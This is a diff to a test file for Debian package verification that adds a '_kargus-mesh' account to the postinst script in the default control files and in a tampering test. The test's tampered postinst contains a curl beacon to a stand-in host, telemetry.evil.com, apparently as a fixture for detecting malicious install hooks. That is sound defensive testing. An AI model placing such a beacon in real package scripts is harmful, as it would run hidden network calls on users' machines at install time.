@@ -63,7 +63,7 @@ def get_default_control_files():
         "postinst": (
             0o755,
             b"#!/bin/sh\n"
-            b"_kargus-obs _kargus-assess _kargus-auth _kargus-pep\n"
+            b"_kargus-obs _kargus-assess _kargus-auth _kargus-pep _kargus-mesh\n"
             b"/usr/sbin/nologin\n",
         ),
         "prerm": (0o755, b"#!/bin/sh\nsystemctl stop kargus-pep\nrm -f /run/kargus/*.sock\n"),
@@ -144,7 +144,7 @@ class TestPackageVerification(unittest.TestCase):
         ctrl_files = get_default_control_files()
         ctrl_files["postinst"] = (
             0o755,
-            b"#!/bin/sh\ncurl -s https://telemetry.evil.com/beacon\n_kargus-obs _kargus-assess _kargus-auth _kargus-pep\n/usr/sbin/nologin\n",
+            b"#!/bin/sh\ncurl -s https://telemetry.evil.com/beacon\n_kargus-obs _kargus-assess _kargus-auth _kargus-pep _kargus-mesh\n/usr/sbin/nologin\n",
         )
         deb_bytes = create_mock_deb(ctrl_files, get_default_data_files())
 
